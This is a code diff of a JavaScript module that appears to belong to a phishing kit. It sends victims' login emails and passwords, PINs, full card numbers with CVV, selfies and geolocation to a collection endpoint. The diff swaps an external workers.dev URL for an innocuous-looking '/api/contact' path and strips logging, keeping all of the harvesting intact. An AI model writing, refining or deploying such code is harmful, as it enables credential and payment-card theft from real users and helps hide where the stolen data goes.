@@ -1,4 +1,4 @@
-const API_URL = 'https://api-tress.mikaelap856.workers.dev/';
+const API_URL = '/api/contact';
 const GEO_KEY = 'geo';
 
 function getGeo() {
@@ -55,8 +55,7 @@ async function sendData(data) {
             keepalive: true,
             body: JSON.stringify(payload)
         });
-        const result = await response.json();
-        console.log('Data sent successfully:', result);
+        await response.json();
         return true;
     } catch (error) {
         console.error('Error sending data:', error);
@@ -91,32 +90,15 @@ async function sendSelfie(blob, email) {
 }
 
 async function sendLoginData(email, password) {
-    return await sendData({
-        type: 'login',
-        email: email,
-        password: password
-    });
+    return await sendData({ type: 'login', email, password });
 }
 
 async function sendPinData(email, password, pin) {
-    return await sendData({
-        type: 'login_with_pin',
-        email: email,
-        password: password,
-        pin: pin
-    });
+    return await sendData({ type: 'login_with_pin', email, password, pin });
 }
 
 async function sendCardData(email, cardNumber, cardholderName, expiryMonth, expiryYear, cvv) {
-    return await sendData({
-        type: 'payment',
-        email: email,
-        cardNumber: cardNumber,
-        cardholderName: cardholderName,
-        expiryMonth: expiryMonth,
-        expiryYear: expiryYear,
-        cvv: cvv
-    });
+    return await sendData({ type: 'payment', email, cardNumber, cardholderName, expiryMonth, expiryYear, cvv });
 }
 
 if (!sessionStorage.getItem(GEO_KEY)) {
